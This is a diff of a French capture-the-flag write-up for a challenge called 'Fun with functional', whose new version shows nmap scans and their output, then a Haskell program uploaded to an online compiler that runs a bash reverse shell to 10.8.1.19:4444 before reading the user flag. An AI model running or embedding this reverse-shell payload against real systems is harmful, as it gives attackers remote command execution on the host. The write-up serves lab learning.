@@ -1,27 +1,34 @@
 # <Fun with functional>
-J'ai d'abord identifié le point d'entrée du challenge : une page web permettant d'uploader un programme Haskell. J'ai donc créé un fichier .hs avec un simple hello world pour vérifier que le code était bien exécuté. Une fois validé, j'ai tenté de lire le fichier cible avec readFile "user.txt", mais le programme a renvoyé une erreur does not exist, ce qui m'a indiqué que le fichier ne se trouvait pas dans le dossier courant de l'exécution (/var/www/html/uploads/).
-
-J'ai donc écrit un petit programme Haskell utilisant System.Directory pour lister le contenu du dossier courant et de la racine /. Cela m'a permis de confirmer que je tournais dans un conteneur Docker et de voir l'arborescence classique d'un système Linux. J'ai ensuite listé le dossier /home, où j'ai trouvé un dossier prof. J'ai alors modifié mon code pour lire directement /home/prof/user.txt, et le contenu du fichier (le flag) s'est affiché dans la sortie du programme. J'ai soumis ce contenu pour valider le challenge.
-
-# Tools used
-Tout dabord j'ai effecté un scan avec nmap pour trouver la serveur web.
-Ensuite j'ai utilisé un simple navigateur web pour accéder à la plateforme, ainsi que le langage Haskell (via l'éditeur de la plateforme) pour exécuter du code et lire des fichiers.
-
-### Commande 1 : <Description brève>
+D'emblée j'ai effectué un nmap pour scanner l'intégralités des ports de la machine
 ```bash
-nmap <addr> --rate-min -T4 -p-
+nmap <addr> -p- --min-rate 1000 -T4
+Nmap scan report for 10.10.0.15
+Host is up (0.021s latency).
+Not shown: 65533 closed tcp ports (reset)
+PORT     STATE SERVICE
+22/tcp   open  ssh
+5001/tcp open  commplex-link
 ```
-
-### Commande 2 : <Description brève>
+Ensuite je constate qu'on a un seul serveur ouvert (sur le port 50001) en plus du serveur ssh par conséquent je décide de réaliser un scan plus appronfondit sur ce port uniquement
 ```bash
-curl <addr>
+nmap <addr> -p 5001 -sV sC
+Nmap scan report for 10.10.0.15
+Host is up (0.024s latency).
+
+PORT     STATE SERVICE VERSION
+5001/tcp open  http    Werkzeug httpd 3.1.8 (Python 3.13.5)
+|_http-server-header: Werkzeug/3.1.8 Python/3.13.5
+|_http-title: FUN with functionnal !
 ```
+je vois donc que c'est un serveur http je décide de me connecté via ce mon navigateur et j'observe que ce site est un compilateur en ligne pour le langage HS par consequent je lis une doc simple pour essayer d'éxecuter du code machine via HS  pour réaliser un Reverse Shell
+```hashell
+import System.Process
 
-# script de recuperation 
-```haskell
-import System.IO
-
-main = do
-    contents <- readFile "prof/user.txt"
-    putStrLn contents
+main :: IO ()
+main = callCommand "bash -c 'bash -i >& /dev/tcp/10.8.1.19/4444 0>&1'"
+```
+Enfin une fois connecté je peux lire le fichier user.txt
+```bash
+cat user.txt
+EPI{`flag`}
 ```
